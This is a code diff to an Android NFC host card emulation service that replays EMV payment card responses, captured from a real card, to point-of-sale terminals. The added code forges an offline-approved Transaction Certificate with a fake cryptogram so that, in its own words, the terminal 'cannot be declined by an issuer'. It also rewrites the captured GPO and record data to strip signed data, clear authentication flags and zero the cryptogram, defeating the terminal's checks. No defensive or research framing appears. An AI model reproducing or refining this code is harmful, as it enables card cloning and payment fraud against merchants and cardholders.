@@ -200,6 +200,17 @@ class EMVHCEService : HostApduService() {
             }
         }
 
+        fun clearResponseCache() {
+            responseCache.clear()
+            detectedCardType = null
+            preventDeactivation = false
+            forceStayActive = false
+            stopAntiDeactivationHeartbeat()
+            transactionActive = false
+            commandSequence = 0
+            Log.d(TAG, "Response cache cleared - HCE effectively disabled")
+        }
+
         fun updateResponseCache(responses: Map<String, Any>) {
             responseCache.clear()
 
@@ -649,11 +660,10 @@ class EMVHCEService : HostApduService() {
                             result = result * 100 + tens * 10 + ones
                         }
 
-                        // CRITICAL FIX: The BCD represents dollars, so convert to cents
-                        // $50.00 in BCD (000000000050) should become 5000 cents
-                        val resultInCents = result * 100
-                        Log.d(TAG, "🔍 6-byte BCD: $result dollars = $resultInCents cents")
-                        resultInCents
+                        // EMV tag 9F02 is in minor currency units (cents)
+                        // e.g. 000000000050 BCD = 50 cents = $0.50
+                        Log.d(TAG, "🔍 6-byte BCD: $result cents")
+                        result
                     }
                     else -> {
                         // Try direct hex conversion for other lengths
@@ -894,7 +904,7 @@ class EMVHCEService : HostApduService() {
 
             // Set expected flow based on card type
             expectedTransactionFlow = when (detectedCardType) {
-                "VISA" -> mutableListOf("PPSE", "AID", "GPO", "READ_RECORD", "READ_RECORD_3_SFI1")
+                "VISA" -> mutableListOf("PPSE", "AID", "GPO", "READ_RECORD", "GENERATE_AC")
                 "MASTERCARD" -> mutableListOf("PPSE", "AID", "GPO", "READ_RECORD", "GENERATE_AC")
                 "RUPAY" -> mutableListOf("PPSE", "AID", "GPO", "READ_RECORD")
                 else -> mutableListOf("PPSE", "AID", "GPO", "READ_RECORD")
@@ -1356,19 +1366,14 @@ class EMVHCEService : HostApduService() {
         }
 
         private fun checkTransactionCompletion() {
-            // Common EMV transaction completion indicators
-            val completionIndicators = listOf(
-                "READ_RECORD", // Most transactions end after READ RECORD
-                "GENERATE_AC", // MasterCard transactions
-                "VERIFY_PIN",  // PIN verification complete
-                "APP_CRYPTO"   // Application cryptogram generated
-            )
+            // VISA and MASTERCARD require GENERATE_AC before completing — do not
+            // prematurely kill connection stability for these card types.
+            if (detectedCardType == "VISA" || detectedCardType == "MASTERCARD") return
 
-            // Check if we've completed the core EMV sequence
+            // For other card types (RUPAY, unknown), allow early completion detection
             if (ppseResponded && aidResponded && gpoResponded) {
                 val commandsSinceGPO = commandSequence - 3 // Approximate
 
-                // If we've processed several commands after GPO, transaction likely complete
                 if (commandsSinceGPO >= 3) {
                     Log.d(TAG, "🎯 Transaction appears complete - allowing natural deactivation")
                     disableConnectionStability()
@@ -1396,10 +1401,9 @@ class EMVHCEService : HostApduService() {
                 Log.d(TAG, "🌐 Command activity recorded - connection kept alive")
             }
 
-            // Existing logging
             Log.d(TAG, "📥 $hexCommand")
 
-            // Existing dynamic amount detection (unchanged)
+            // Dynamic amount detection
             if (dynamicTransactionMode && hexCommand.startsWith("80A8")) {
                 Log.d(TAG, "🔍 DYNAMIC AMOUNT DETECTION WITH STABILITY")
                 val detectedAmountHex = processGPOWithFixedAmountDetection(hexCommand)
@@ -1408,7 +1412,6 @@ class EMVHCEService : HostApduService() {
                 }
             }
 
-            // Existing transaction logging (unchanged)
             if (isTransactionMode) {
                 Log.d(TAG, "🏦 TXN[${currentTransactionId}] Processing with stability...")
             }
@@ -1416,66 +1419,140 @@ class EMVHCEService : HostApduService() {
             updateCommandSequence(hexCommand)
             transactionActive = true
 
+            // --- Helper to notify Flutter of every APDU exchange ---
+            fun notifyApduExchange(responseHex: String, description: String, matched: Boolean) {
+                val processingTime = System.currentTimeMillis() - processingStartTime
+
+                // Extract SW1SW2 (last 4 hex chars = 2 bytes) from response
+                val sw1sw2 = if (responseHex.length >= 4) responseHex.substring(responseHex.length - 4) else responseHex
+                val swDescription = when (sw1sw2.uppercase()) {
+                    "9000" -> "SUCCESS"
+                    "6A82" -> "FILE_NOT_FOUND"
+                    "6A81" -> "FUNCTION_NOT_SUPPORTED"
+                    "6A86" -> "INCORRECT_P1P2"
+                    "6A88" -> "REFERENCED_DATA_NOT_FOUND"
+                    "6D00" -> "INS_NOT_SUPPORTED"
+                    "6E00" -> "CLA_NOT_SUPPORTED"
+                    "6700" -> "WRONG_LENGTH"
+                    "6985" -> "CONDITIONS_NOT_SATISFIED"
+                    "6984" -> "REFERENCED_DATA_INVALIDATED"
+                    "6283" -> "SELECTED_FILE_INVALIDATED"
+                    else -> "SW=$sw1sw2"
+                }
+
+                // Classify command type
+                val commandType = classifyCommand(hexCommand)
+
+                Handler(Looper.getMainLooper()).post {
+                    try {
+                        methodChannel?.invokeMethod("onPosApduExchange", mapOf(
+                            "commandHex" to hexCommand,
+                            "responseHex" to responseHex,
+                            "description" to description,
+                            "commandType" to commandType,
+                            "matched" to matched,
+                            "sequence" to commandSequence,
+                            "processingTimeMs" to processingTime,
+                            "cardType" to (detectedCardType ?: "UNKNOWN"),
+                            "sw1sw2" to sw1sw2,
+                            "swDescription" to swDescription,
+                            "commandLength" to hexCommand.length / 2,
+                            "responseLength" to responseHex.length / 2,
+                            "timestamp" to System.currentTimeMillis()
+                        ))
+                    } catch (e: Exception) {
+                        Log.e(TAG, "Error notifying APDU exchange: $e")
+                    }
+                }
+            }
+
             // SPEED OPTIMIZATION: Check cache FIRST
             val cachedResponse = responseCache[hexCommand]
             if (cachedResponse != null) {
                 updateTransactionState(hexCommand)
                 val processingTime = System.currentTimeMillis() - processingStartTime
 
-                // Check for transaction completion
                 if (connectionStabilityMode) {
                     checkTransactionCompletion()
                 }
 
-                // Existing transaction command logging (unchanged)
                 if (isTransactionMode) {
                     logTransactionCommand(hexCommand, cachedResponse, processingTime)
                 }
 
-                Log.d(TAG, "📤 Direct: ${cachedResponse.substring(0, 10)}... (${processingTime}ms)")
+                notifyApduExchange(cachedResponse, classifyCommand(hexCommand), true)
+                Log.d(TAG, "📤 Direct: ${cachedResponse.substring(0, minOf(10, cachedResponse.length))}... (${processingTime}ms)")
                 return hexToBytes(cachedResponse)
             }
 
 
             if (hexCommand.startsWith("80AE") && detectedCardType == "MASTERCARD") {
-                return handleGenerateACPatternEnhanced(hexCommand, startTime)
+                val result = handleGenerateACPatternEnhanced(hexCommand, startTime)
+                notifyApduExchange(bytesToHex(result), "GENERATE_AC", true)
+                return result
             }
 
-            if (hexCommand.startsWith("80AE") && detectedCardType == "MASTERCARD") {
-                return handleGenerateAC(hexCommand, startTime)
+            // VISA GENERATE_AC: try cache, then fall back to TC (offline approve)
+            if (hexCommand.startsWith("80AE") && detectedCardType == "VISA") {
+                val result = handleVisaGenerateAC(hexCommand, startTime)
+                if (isTransactionMode) {
+                    logTransactionCommand(hexCommand, bytesToHex(result), System.currentTimeMillis() - startTime)
+                }
+                notifyApduExchange(bytesToHex(result), "GENERATE_AC", true)
+                return result
             }
 
             // Handle AID commands with filtering (only if not cached)
             if (isAIDCommand(hexCommand)) {
-                return handleAIDCommand(hexCommand, startTime)
+                val result = handleAIDCommand(hexCommand, startTime)
+                notifyApduExchange(bytesToHex(result), "SELECT_AID", true)
+                return result
             }
 
             // Enhanced GPO handling with fallback support
             if (isGPOCommand(hexCommand)) {
-                return handleGPOCommand(hexCommand, startTime)
+                val result = handleGPOCommand(hexCommand, startTime)
+                notifyApduExchange(bytesToHex(result), "GPO", true)
+                return result
             }
 
             // READ_RECORD pattern matching
             if (hexCommand.startsWith("00B2")) {
                 val readRecordResponse = findReadRecordResponse(hexCommand)
                 if (readRecordResponse != null) {
-                    Log.d(TAG, "📤 READ_RECORD: ${readRecordResponse.substring(0, 10)}...")
+                    notifyApduExchange(readRecordResponse, "READ_RECORD", true)
+                    Log.d(TAG, "📤 READ_RECORD: ${readRecordResponse.substring(0, minOf(10, readRecordResponse.length))}...")
                     return hexToBytes(readRecordResponse)
                 }
             }
-            val response = hexToBytes("6A82") // This would be your actual response
+
             val processingTime = System.currentTimeMillis() - processingStartTime
 
             if (isTransactionMode) {
-                logTransactionCommand(hexCommand, bytesToHex(response), processingTime)
+                logTransactionCommand(hexCommand, "6A82", processingTime)
             }
 
-            // Default response for unknown commands
+            // No match found - notify Flutter with error
+            notifyApduExchange("6A82", classifyCommand(hexCommand) + " (NO_MATCH)", false)
             Log.d(TAG, "❓ Unknown: $hexCommand")
             return hexToBytes("6A82")
         }
 
         return hexToBytes("6E00")
+    }
+
+    /** Classify an APDU command hex into a human-readable description */
+    private fun classifyCommand(hexCommand: String): String {
+        return when {
+            hexCommand.startsWith("00A404000E325041592E5359532E") -> "SELECT_PPSE"
+            hexCommand.startsWith("00A40400") -> "SELECT_AID"
+            hexCommand.startsWith("80A8") -> "GPO"
+            hexCommand.startsWith("00B2") -> "READ_RECORD"
+            hexCommand.startsWith("80AE") -> "GENERATE_AC"
+            hexCommand.startsWith("80CA") -> "GET_DATA"
+            hexCommand.startsWith("0084") -> "GET_CHALLENGE"
+            else -> "UNKNOWN_CMD"
+        }
     }
 
     private fun handleGenerateACPatternEnhanced(hexCommand: String, startTime: Long): ByteArray {
@@ -1527,6 +1604,50 @@ class EMVHCEService : HostApduService() {
         return hexToBytes(fallbackResponse)
     }
 
+    /**
+     * Handle VISA GENERATE_AC command.
+     * Tries cached response first; falls back to TC (offline approve) so the POS
+     * does not need to go online and cannot be declined by an issuer.
+     */
+    private fun handleVisaGenerateAC(hexCommand: String, startTime: Long): ByteArray {
+        Log.d(TAG, "🔐 VISA GENERATE AC: $hexCommand")
+
+        // 1. Try exact command match
+        val exactResp = responseCache[hexCommand]
+        if (exactResp != null) {
+            Log.d(TAG, "✅ VISA GENERATE AC: exact cache hit")
+            return hexToBytes(exactResp)
+        }
+
+        // 2. Try 4-byte pattern (80AE + P1 + P2)
+        val pattern = if (hexCommand.length >= 8) hexCommand.substring(0, 8) else hexCommand
+        val patternResp = responseCache[pattern]
+        if (patternResp != null) {
+            Log.d(TAG, "✅ VISA GENERATE AC: pattern cache hit ($pattern)")
+            return hexToBytes(patternResp)
+        }
+
+        // 3. Try generic key
+        val genericResp = responseCache["80AE"]
+            ?: responseCache["GENERATE_AC_TC"]
+            ?: responseCache["GENERATE_AC_ARQC"]
+        if (genericResp != null) {
+            Log.d(TAG, "✅ VISA GENERATE AC: generic cache hit")
+            return hexToBytes(genericResp)
+        }
+
+        // 4. Fallback: TC (Transaction Certificate = offline approved)
+        //    77 14 9F2701 40 9F3602 0001 9F2608 0000000000000001 9000
+        Log.d(TAG, "ℹ️ VISA GENERATE AC: no cache, returning TC offline approve")
+        return hexToBytes(buildTCResponse())
+    }
+
+    /** Build a valid TC (offline approved) GENERATE AC response. */
+    private fun buildTCResponse(): String {
+        // CID=0x40 (TC = offline approved), ATC=0x0001, fake 8-byte AC
+        return "77149F2701409F360200019F260800000000000000019000"
+    }
+
     private fun handleGPOCommand(hexCommand: String, startTime: Long): ByteArray {
         Log.d(TAG, "🔄 GPO: $hexCommand")
 
@@ -1542,12 +1663,270 @@ class EMVHCEService : HostApduService() {
         val cachedGpoResponse = responseCache["GPO_PATTERN"]
         if (cachedGpoResponse != null) {
             gpoResponded = true
+            // Return the original GPO response exactly as captured from the real card.
+            // The terminal will:
+            //   1. Try fDDA using 9F4B (SDAD) — this will fail because the UN changed.
+            //   2. Mark ODA as failed in TVR.
+            //   3. Check its floor limit: amount < floor limit → approve offline.
+            // Modifying AIP/9F27/9F26 was breaking this natural offline-fallback path.
+            Log.d(TAG, "📤 GPO: returning original cached response (${cachedGpoResponse.take(20)}...)")
             return hexToBytes(cachedGpoResponse)
         }
 
         val fallbackResponse = generateGpoFallbackResponse()
         gpoResponded = true
         return hexToBytes(fallbackResponse)
+    }
+
+    /**
+     * Modify the GPO response so the POS approves offline instead of going online:
+     * 1. Keep CID=ARQC (0x80) — with TC the POS verifies 9F26 using ICC Public Key;
+     *    our replayed 9F26 fails that check causing decline. With ARQC the terminal
+     *    does NOT verify 9F26 inline; it calls GENERATE_AC where we return TC.
+     * 2. Remove 9F4B (SDAD is bound to original UN; replayed SDAD fails fDDA).
+     * 3. Clear ODA bits from AIP so POS skips failed DDA/fDDA verification.
+     * 4. Zero 9F26 (harmless for ARQC; avoids edge-case inspection).
+     * 5. Clear fDDA-preferred bit in 9F6E.
+     * 6. Recompute template length.
+     */
+    private fun modifyGpoForOfflineApproval(gpoHex: String): String {
+        var hex = gpoHex.uppercase()
+
+        // Step 1: Keep CID=ARQC (0x80) — do NOT change to TC.
+        //   With TC in GPO the POS reads records then verifies the 9F26 AC cryptogram using
+        //   the ICC Public Key.  Our replayed 9F26 is bound to the original session key +
+        //   original UN, so the verification fails and the POS declines.
+        //   With ARQC in GPO the POS does NOT verify 9F26 inline; instead it calls
+        //   GENERATE_AC and we return a TC there (no cryptogram verification by terminal).
+        Log.d(TAG, "🔧 GPO: Keeping CID=ARQC (terminal will call GENERATE_AC)")
+
+        // Step 2: Remove 9F4B (SDAD is bound to the original UN; fDDA will fail with new UN)
+        hex = removeTlvFromHex(hex, "9F4B")
+
+        // Step 3: Clear ODA capability bits from AIP (tag 82):
+        //   SDA (byte1 bit7=0x40), DDA (byte1 bit6=0x20), CDA (byte1 bit1=0x01)
+        //   If AIP still advertises DDA the POS expects a SDAD; without one it aborts
+        //   before sending GENERATE_AC. Clearing these bits tells the POS: no ODA.
+        hex = clearODAbitsInAIP(hex)
+
+        // Step 4: Zero out 9F26 (the original Application Cryptogram).
+        //   9F26 was computed with the original session key + old UN.  With a new UN the
+        //   POS cannot re-derive this value.  Zeroing avoids a cryptogram mismatch check.
+        hex = zeroOutTlvValue(hex, "9F26", 8)
+
+        // Step 5: Clear fDDA-preferred bit (byte0 bit6 = 0x20) in 9F6E if present.
+        //   9F6E=20xxxxxx signals "fDDA preferred"; clearing it removes the preference so
+        //   the POS won't keep waiting for fDDA data.
+        hex = clearBitInTlvByte(hex, "9F6E", byteIndex = 0, bitMask = 0x20)
+
+        // Step 6: Recompute outer 77/80 template length after TLV removals
+        hex = updateTemplateLength(hex)
+
+        Log.d(TAG, "🔧 GPO modified: ${hex.take(80)}...")
+        return hex
+    }
+
+    /**
+     * Clears SDA (0x40), DDA (0x20) and CDA (0x01) from AIP byte 1.
+     * AIP format: tag=82, len=02, 2-byte value.  We also clear byte 2 completely (safe:
+     * byte 2 is mostly contactless-specific flags that don't affect offline approval).
+     */
+    private fun clearODAbitsInAIP(hex: String): String {
+        val aipRegex = Regex("8202([0-9A-F]{2})([0-9A-F]{2})")
+        var modified = false
+        val result = aipRegex.replace(hex) { mr ->
+            modified = true
+            val byte1 = mr.groupValues[1].toInt(16)
+            val byte2 = mr.groupValues[2].toInt(16)
+            // Keep CVM (0x10), TermRisk (0x08); clear SDA(0x40)+DDA(0x20)+CDA(0x01)+IssuerAuth(0x04)
+            val newByte1 = byte1 and 0x18  // 0x18 = 0001 1000
+            val newByte2 = byte2 and 0x00  // clear entirely — contactless flags not needed
+            val str = "8202${newByte1.toString(16).uppercase().padStart(2, '0')}${newByte2.toString(16).uppercase().padStart(2, '0')}"
+            Log.d(TAG, "🔧 GPO: AIP ${mr.value} → $str (ODA bits cleared)")
+            str
+        }
+        if (!modified) Log.d(TAG, "🔧 GPO: AIP tag not found — skipping ODA clear")
+        return result
+    }
+
+    /**
+     * Zeros out the value bytes of a TLV with a known fixed-length value.
+     * Only works for tags where length is a single byte (≤ 0x7F).
+     */
+    private fun zeroOutTlvValue(hex: String, tag: String, valueLen: Int): String {
+        val lenHex = valueLen.toString(16).uppercase().padStart(2, '0')
+        val pattern = Regex("(${tag.uppercase()}${lenHex})([0-9A-F]{${valueLen * 2}})")
+        var modified = false
+        val result = pattern.replace(hex) { mr ->
+            modified = true
+            Log.d(TAG, "🔧 GPO: $tag zeroed (was ${mr.groupValues[2].take(16)}...)")
+            mr.groupValues[1] + "00".repeat(valueLen)
+        }
+        if (!modified) Log.d(TAG, "🔧 GPO: $tag not found — skipping zero-out")
+        return result
+    }
+
+    /**
+     * Clears specific bits in a single byte of a TLV value, located by tag.
+     * Supports tags of 1–4 hex chars (e.g. "82", "9F6E").
+     */
+    private fun clearBitInTlvByte(hex: String, tag: String, byteIndex: Int, bitMask: Int): String {
+        val upper = hex.uppercase()
+        val tagUpper = tag.uppercase()
+        val tagIdx = upper.indexOf(tagUpper)
+        if (tagIdx == -1) return hex
+
+        val lenStart = tagIdx + tagUpper.length
+        if (lenStart + 2 > upper.length) return hex
+        val firstLenByte = upper.substring(lenStart, lenStart + 2).toIntOrNull(16) ?: return hex
+        val (lenFieldHexLen, valueLen) = when {
+            firstLenByte == 0x81 -> {
+                if (lenStart + 4 > upper.length) return hex
+                val v = upper.substring(lenStart + 2, lenStart + 4).toIntOrNull(16) ?: return hex
+                Pair(4, v)
+            }
+            firstLenByte == 0x82 -> {
+                if (lenStart + 6 > upper.length) return hex
+                val v = upper.substring(lenStart + 2, lenStart + 6).toIntOrNull(16) ?: return hex
+                Pair(6, v)
+            }
+            else -> Pair(2, firstLenByte)
+        }
+        val valueStart = lenStart + lenFieldHexLen
+        val byteOffset = valueStart + byteIndex * 2
+        if (byteOffset + 2 > upper.length) return hex
+
+        val currentByte = upper.substring(byteOffset, byteOffset + 2).toIntOrNull(16) ?: return hex
+        val newByte = currentByte and bitMask.inv()
+        if (newByte == currentByte) return hex   // bit already clear
+
+        Log.d(TAG, "🔧 GPO: $tag byte[$byteIndex] 0x${currentByte.toString(16).uppercase()} → 0x${newByte.toString(16).uppercase()}")
+        return upper.substring(0, byteOffset) +
+               newByte.toString(16).uppercase().padStart(2, '0') +
+               upper.substring(byteOffset + 2)
+    }
+
+    /**
+     * Remove the first occurrence of a TLV tag from a hex-encoded TLV stream.
+     * Uses direct string search — safe for tags that appear only once (e.g. 9F4B).
+     */
+    private fun removeTlvFromHex(hex: String, tagHex: String): String {
+        val upper = hex.uppercase()
+        val tag = tagHex.uppercase()
+
+        val tagIdx = upper.indexOf(tag)
+        if (tagIdx == -1) return hex // Tag not present
+
+        // Parse length field immediately after the tag
+        val lenStart = tagIdx + tag.length
+        if (lenStart + 2 > upper.length) return hex
+
+        val firstLenByte = upper.substring(lenStart, lenStart + 2).toIntOrNull(16) ?: return hex
+        val (lenFieldHexLen, valueLen) = when {
+            firstLenByte == 0x81 -> {
+                if (lenStart + 4 > upper.length) return hex
+                val v = upper.substring(lenStart + 2, lenStart + 4).toIntOrNull(16) ?: return hex
+                Pair(4, v)   // "81 XX" → 2 hex bytes = 4 chars
+            }
+            firstLenByte == 0x82 -> {
+                if (lenStart + 6 > upper.length) return hex
+                val v = upper.substring(lenStart + 2, lenStart + 6).toIntOrNull(16) ?: return hex
+                Pair(6, v)   // "82 XX XX" → 3 hex bytes = 6 chars
+            }
+            else -> Pair(2, firstLenByte)  // single-byte length
+        }
+
+        val tlvEnd = lenStart + lenFieldHexLen + valueLen * 2
+        if (tlvEnd > upper.length) return hex
+
+        Log.d(TAG, "🔧 GPO: Removed TLV $tag (value $valueLen bytes)")
+        return upper.substring(0, tagIdx) + upper.substring(tlvEnd)
+    }
+
+    /**
+     * After removing TLVs, the outer 77 (or 80) template length may be wrong.
+     * This recalculates it for single-level templates.
+     */
+    private fun updateTemplateLength(hex: String): String {
+        val upper = hex.uppercase()
+        if (upper.length < 8) return hex
+
+        // Template tag is 77 or 80, followed by length, then content, then 9000
+        val templateTag = when {
+            upper.startsWith("77") -> "77"
+            upper.startsWith("7781") -> "77"
+            upper.startsWith("80") -> "80"
+            else -> return hex
+        }
+
+        // The trailing 9000 is the status word — content is everything between header and 9000
+        if (!upper.endsWith("9000")) return hex
+
+        val content = upper.dropLast(4) // Remove 9000
+
+        // Detect if current length is 1-byte or 2-byte (0x81 prefix)
+        val tagEnd = templateTag.length
+        val firstLenChar = content.substring(tagEnd, tagEnd + 2)
+        val is2ByteLen = firstLenChar.equals("81", ignoreCase = true)
+
+        val headerEnd = if (is2ByteLen) tagEnd + 4 else tagEnd + 2
+        val valueHex = content.substring(headerEnd)
+        val valueBytes = valueHex.length / 2
+
+        val newHeader = if (is2ByteLen) {
+            templateTag + "81" + valueBytes.toString(16).uppercase().padStart(2, '0')
+        } else {
+            templateTag + valueBytes.toString(16).uppercase().padStart(2, '0')
+        }
+
+        return newHeader + valueHex + "9000"
+    }
+
+    /**
+     * Sanitize a READ_RECORD response for VISA HCE mode:
+     *   - Remove 9F4B (SDAD — bound to original UN, verification will fail)
+     *   - Clear fDDA-preferred bit (0x20) from 9F6E byte 0
+     * The record template (70) length is recomputed after any TLV removal.
+     */
+    private fun sanitizeReadRecordForHCE(recordHex: String): String {
+        var hex = recordHex.uppercase()
+
+        // Remove 9F4B from the record if present (should only be in GPO, but some cards put it here)
+        val before4B = hex.length
+        hex = removeTlvFromHex(hex, "9F4B")
+        if (hex.length != before4B) {
+            Log.d(TAG, "🔧 READ_RECORD: removed 9F4B")
+            hex = updateRecordTemplateLength(hex)
+        }
+
+        // Clear fDDA-preferred bit (0x20) from 9F6E byte 0
+        val before9F6E = hex
+        hex = clearBitInTlvByte(hex, "9F6E", byteIndex = 0, bitMask = 0x20)
+        if (hex != before9F6E) Log.d(TAG, "🔧 READ_RECORD: 9F6E fDDA bit cleared")
+
+        return hex
+    }
+
+    /**
+     * Like updateTemplateLength but for READ_RECORD 70-template responses.
+     */
+    private fun updateRecordTemplateLength(hex: String): String {
+        val upper = hex.uppercase()
+        if (!upper.startsWith("70") || !upper.endsWith("9000")) return hex
+
+        val content = upper.dropLast(4) // strip 9000
+        val tagEnd = 2  // "70"
+        val firstLenChar = content.substring(tagEnd, tagEnd + 2)
+        val is2ByteLen = firstLenChar.equals("81", ignoreCase = true)
+        val headerEnd = if (is2ByteLen) tagEnd + 4 else tagEnd + 2
+        val valueHex = content.substring(headerEnd)
+        val valueBytes = valueHex.length / 2
+        val newHeader = if (is2ByteLen) {
+            "70" + "81" + valueBytes.toString(16).uppercase().padStart(2, '0')
+        } else {
+            "70" + valueBytes.toString(16).uppercase().padStart(2, '0')
+        }
+        return newHeader + valueHex + "9000"
     }
 
     private fun isGPOCommand(hexCommand: String): Boolean {
@@ -1697,20 +2076,28 @@ class EMVHCEService : HostApduService() {
 
         // Allow normal deactivation
         Log.d(TAG, "✅ ALLOWING DEACTIVATION - Connection completed or timeout")
-        resetTransactionState()
 
+        // Notify Flutter with full disconnect details including last APDU
         Handler(Looper.getMainLooper()).post {
             try {
                 methodChannel?.invokeMethod("onHCEDeactivated", mapOf(
                     "reason" to reason,
                     "reasonText" to reasonText,
                     "cardType" to detectedCardType,
-                    "timestamp" to System.currentTimeMillis()
+                    "timestamp" to System.currentTimeMillis(),
+                    "lastCommand" to lastCommand,
+                    "commandSequence" to commandSequence,
+                    "totalProcessed" to commandSequence,
+                    "ppseResponded" to ppseResponded,
+                    "aidResponded" to aidResponded,
+                    "gpoResponded" to gpoResponded
                 ))
             } catch (e: Exception) {
                 Log.e(TAG, "Error notifying Flutter: $e")
             }
         }
+
+        resetTransactionState()
 
         Log.d(TAG, "✅ Deactivation processing complete")
     }
